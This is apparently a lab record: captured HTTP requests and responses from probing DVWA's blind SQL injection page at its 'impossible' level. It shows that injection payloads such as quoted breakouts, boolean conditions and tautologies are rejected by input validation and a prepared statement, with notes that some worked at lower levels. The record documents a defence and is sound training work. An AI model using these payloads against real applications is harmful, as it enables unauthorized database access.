@@ -1,0 +1,200 @@
+DVWA SQLi (Blind) IMPOSSIBLE — probe transcripts (negative-result evidence)
+Captured 2026-08-17 from Kali via Burp proxy ([REDACTED_INTERNAL_IP]:8080).
+Each block: verbatim GET request (fresh per-request user_token) + verbatim
+response headers + the oracle line from the SAME response.
+Note: TRUE renders "User ID exists" (HTTP 200), FALSE/rejected renders
+"User ID is MISSING" (HTTP 404) — but every injection payload lands in the
+rejected bucket: the is_numeric() gate + prepared statement close the
+oracle. Full pairs also in Burp proxy history.
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=1&Submit=Submit&user_token=5901f72956c65218720c54620f5f48e8 HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 16:04:30 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4809
+Keep-Alive: timeout=5, max=99
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=6&Submit=Submit&user_token=aeae1d1147ede444159e7c25f808bc7e HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 404 Not Found
+Date: Mon, 17 Aug 2026 16:04:31 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4815
+Keep-Alive: timeout=5, max=97
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=1%27+AND+%271%27%3D%271&Submit=Submit&user_token=7c77381cbe0b8d3e24a6b723785074c3 HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+(decoded id: 1' AND '1'='1 — quoted breakout, WORKED at high; DEAD here)
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 404 Not Found
+Date: Mon, 17 Aug 2026 16:04:31 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4815
+Keep-Alive: timeout=5, max=95
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=1+AND+1%3D1&Submit=Submit&user_token=df6af6401672d74fa0a24b0fb810007e HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+(decoded id: 1 AND 1=1 — coercion path, WORKED at low/medium; DEAD here)
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 404 Not Found
+Date: Mon, 17 Aug 2026 16:04:31 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4815
+Keep-Alive: timeout=5, max=93
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=1%27+OR+%271%27%3D%271&Submit=Submit&user_token=32f175e6aaf6d61b38b8a933f5ac867f HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+(decoded id: 1' OR '1'='1 — tautology; DEAD)
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 404 Not Found
+Date: Mon, 17 Aug 2026 16:04:31 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4815
+Keep-Alive: timeout=5, max=91
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=1e0&Submit=Submit&user_token=ec8763268af295638579c878b1228f8f HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+(decoded id: 1e0 — scientific notation passes is_numeric(), coerces to 1)
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 16:04:31 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4809
+Keep-Alive: timeout=5, max=89
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, Kali via Burp proxy; fresh user_token per request)
+=================================================================
+GET /dvwa/vulnerabilities/sqli_blind/?id=0x1&Submit=Submit&user_token=19d608c59b74b86cdb384019c139c5b1 HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=impossible; PHPSESSID=lnt4o3sm2m436ga691mdbg098c
+
+(decoded id: 0x1 — hex rejected by is_numeric())
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line from same response)
+-----------------------------------------------------------------
+HTTP/1.1 404 Not Found
+Date: Mon, 17 Aug 2026 16:04:32 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4815
+Keep-Alive: timeout=5, max=87
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
